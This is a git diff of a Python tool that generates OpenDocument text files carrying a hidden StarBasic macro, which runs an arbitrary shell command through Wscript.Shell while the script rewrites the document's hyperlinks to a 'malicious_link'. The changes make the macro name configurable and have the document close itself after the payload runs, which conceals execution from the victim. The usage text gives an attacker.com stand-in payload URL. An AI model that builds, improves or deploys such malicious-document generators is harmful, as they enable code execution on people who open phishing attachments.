@@ -4,6 +4,7 @@ import sys
 import argparse
 from lxml import etree
 
+main_name = "Main"
 
 def generate_macro_xml(payload):
     """Generate the macro XML content"""
@@ -12,8 +13,8 @@ def generate_macro_xml(payload):
 <script:module xmlns:script="http://openoffice.org/2000/script" script:name="Module1" script:language="StarBasic" script:moduleType="normal">REM ***** BASIC *****
 
 '''    
-    macro_payload= macro_payload + """
-Sub Main
+    macro_payload= macro_payload + f"""
+Sub {main_name}
 	Dim Str as String
 
 """
@@ -23,6 +24,8 @@ Sub Main
 
     macro_payload = macro_payload + """
 	CreateObject("Wscript.Shell").Run(Str, 0, False)
+    Wait 1000
+    ThisComponent.close(True)
 End Sub
 </script:module>"""
 
@@ -43,14 +46,15 @@ def generate_od(output_filename, link, payload):
             # Parse and modify content.xml
             content_xml = etree.parse(content_xml_file)
             root = content_xml.getroot()
-            
+
             # Find and replace links in the XML
             namespaces = {
                 'office': 'urn:oasis:names:tc:opendocument:xmlns:office:1.0',
                 'text': 'urn:oasis:names:tc:opendocument:xmlns:text:1.0',
-                'xlink': 'http://www.w3.org/1999/xlink'
+                'xlink': 'http://www.w3.org/1999/xlink',
+                'script': 'urn:oasis:names:tc:opendocument:xmlns:script:1.0'
             }
-            
+
             # Find all links (hyperlinks in ODT are usually text:a elements)
             for link_elem in root.xpath('//text:a', namespaces=namespaces):
                 if '{http://www.w3.org/1999/xlink}href' in link_elem.attrib:
@@ -94,7 +98,7 @@ def generate_od(output_filename, link, payload):
 
 
 if __name__ == "__main__":
-    if len(sys.argv) < 3 :
+    if len(sys.argv) < 4:
         print("Usage: python generate_od.py <output.odt> <link> <payload>")
         print("Example: python generate_od.py crafted.odt http://attacker.com/payload 'cmd /c calc.exe'")
         sys.exit(1)
@@ -102,4 +106,6 @@ if __name__ == "__main__":
     output_file = sys.argv[1]
     malicious_link = sys.argv[2]
     macro_payload = sys.argv[3]
+    if len(sys.argv) > 4:
+        main_name = sys.argv[4]
     generate_od(output_file, malicious_link, macro_payload)
